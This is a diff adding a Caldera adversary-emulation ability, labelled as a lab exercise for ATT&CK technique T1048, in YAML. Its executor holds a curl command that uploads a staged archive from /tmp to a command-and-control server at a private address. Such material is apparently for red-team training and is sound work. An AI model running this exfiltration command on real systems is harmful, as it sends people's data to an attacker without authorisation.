@@ -1,0 +1,15 @@
+- requirements: []
+  name: Lab - Exfiltration to C2
+  description: Exfiltrates archive from tmp to Caldera C2 server
+  tactic: exfiltration
+  technique_id: T1048
+  technique_name: Exfiltration Over Alternative Protocol
+  executors:
+  - cleanup: []
+    timeout: 60
+    platform: linux
+    name: sh
+    payloads: []
+    parsers: []
+    command: 'curl -k -X POST -H "X-Request-Id: $(hostname)-#{paw}" -F "data=@/tmp/staged_data.tar.gz" https://10.72.0.11:8889/file/upload'
+  id: a64bb1c6-3b97-4cc9-a51b-696920ec2195
